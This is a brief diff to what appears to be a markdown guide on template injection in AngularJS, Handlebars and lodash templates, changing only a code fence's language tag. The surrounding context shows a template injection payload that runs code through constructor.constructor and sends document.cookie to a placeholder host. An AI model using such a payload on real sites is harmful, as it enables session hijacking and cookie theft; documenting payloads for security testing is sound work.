@@ -106,7 +106,7 @@ noscript, malformed tags):
 Server or client templates evaluating expressions (AngularJS legacy, Handlebars
 helpers, lodash templates):
 
-```
+```text
 {{constructor.constructor('fetch(`//x.tld?c=`+document.cookie)')()}}
 ```
 
